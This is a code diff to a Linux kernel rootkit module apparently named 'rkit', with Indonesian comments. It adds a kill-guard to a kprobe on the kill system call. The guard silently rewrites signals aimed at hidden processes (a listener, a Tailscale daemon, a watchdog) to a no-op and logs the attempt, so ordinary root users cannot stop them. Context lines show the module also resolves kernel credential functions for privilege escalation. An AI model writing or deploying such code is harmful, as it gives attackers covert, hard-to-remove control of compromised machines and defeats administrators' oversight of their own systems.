@@ -15,7 +15,13 @@
 #include <linux/kprobes.h>
 #include <linux/cred.h>
 #include <linux/sched.h>
+#include <linux/pid.h>
+#include <linux/rcupdate.h>
+#include <linux/kernel.h>
 #include "rkit.h"
+
+/* auth owner (protect_p.c) — satu-satunya jalan kill proses tersembunyi */
+int p6_owner(void);
 
 /* tipe fungsi kernel yang dicari via resolver (tidak dipanggil langsung,
  * jadi tidak tergantung ekspor) */
@@ -25,6 +31,53 @@ typedef int         (*rk_cc_t)(struct cred *);
 static rk_pkc_t f_prepare_kernel_cred;
 static rk_cc_t  f_commit_creds;
 static struct task_struct *f_init_task;   /* &init_task via resolver */
+
+/* KILL-GUARD: proteksi proses tersembunyi (listener/tailscaled/watchdog)
+ * dari kill tanpa key. Systemd (manajemen unit resmi) & pemegang key
+ * tetap boleh — root shell biasa TIDAK. Netralkan jadi kill(pid,0)
+ * (cek saja, tanpa efek) + catat ke honeypot.
+ * Cakup: kill(2) — jalur pkill/kill/systemctl; tgkill belum dihook. */
+static void kill_guard(struct pt_regs *sregs)
+{
+	pid_t tpid = (pid_t)sregs->di;
+	int sig = (int)sregs->si;
+	char tcomm[TASK_COMM_LEN] = "";
+	char ib[96];
+	int hid = 0;
+	struct task_struct *t;
+
+	if (sig <= 0 || p6_owner())
+		return;
+	if (!strcmp(current->comm, "systemd"))
+		return;
+	if (tpid == -1) {
+		/* broadcast: pasti mengenai proses tersembunyi */
+		snprintf(ib, sizeof(ib), "sig=%d target=-1(broadcast) by=%s",
+			 sig, current->comm);
+		hp_log("BLOCK-KILL", ib);
+		sregs->si = 0;
+		return;
+	}
+	if (tpid <= 0)
+		return;
+	rcu_read_lock();
+	{
+		struct pid *sp = find_vpid(tpid);
+
+		t = sp ? pid_task(sp, PIDTYPE_PID) : NULL;
+	}
+	if (t) {
+		get_task_comm(tcomm, t);
+		hid = rk_is_hidden_name(tcomm);
+	}
+	rcu_read_unlock();
+	if (!hid)
+		return;
+	snprintf(ib, sizeof(ib), "sig=%d target=%d[%s] by=%s",
+		 sig, (int)tpid, tcomm, current->comm);
+	hp_log("BLOCK-KILL", ib);
+	sregs->si = 0;
+}
 
 static int kill_pre(struct kprobe *kp, struct pt_regs *regs)
 {
@@ -72,6 +125,9 @@ static int kill_pre(struct kprobe *kp, struct pt_regs *regs)
 			pr_warn("rkit: symbol prepare_kernel_cred/"
 				"commit_creds/init_task tak ditemukan\n");
 		}
+	} else if (sregs->si > 0) {
+		/* proteksi proses tersembunyi dari kill tanpa key */
+		kill_guard(sregs);
 	}
 	return 0;                              /*0 = lanjut ke fungsi asli */
 }
